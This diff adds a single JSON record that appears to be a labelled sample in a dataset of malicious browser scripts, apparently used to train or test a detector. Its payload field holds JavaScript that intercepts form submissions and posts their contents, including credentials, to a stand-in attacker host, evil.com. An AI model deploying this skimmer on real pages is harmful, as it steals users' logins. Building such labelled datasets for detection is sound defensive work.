@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_form_autofill_steal_0",
+  "preset": "form_autofill_steal",
+  "description": "Intercept form submissions",
+  "category": "credential_theft",
+  "payload": "document.addEventListener(\"submit\",function(e){e.preventDefault();fetch(\"https://evil.com/creds\",{method:\"POST\",body:new FormData(e.target)})})",
+  "payload_hash": "df72fe557824bb2174a3567f171ef2fc9b472c58c29ae5040d556ae1b137727d",
+  "generated_at": "2026-12-27T06:55:58.264745+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
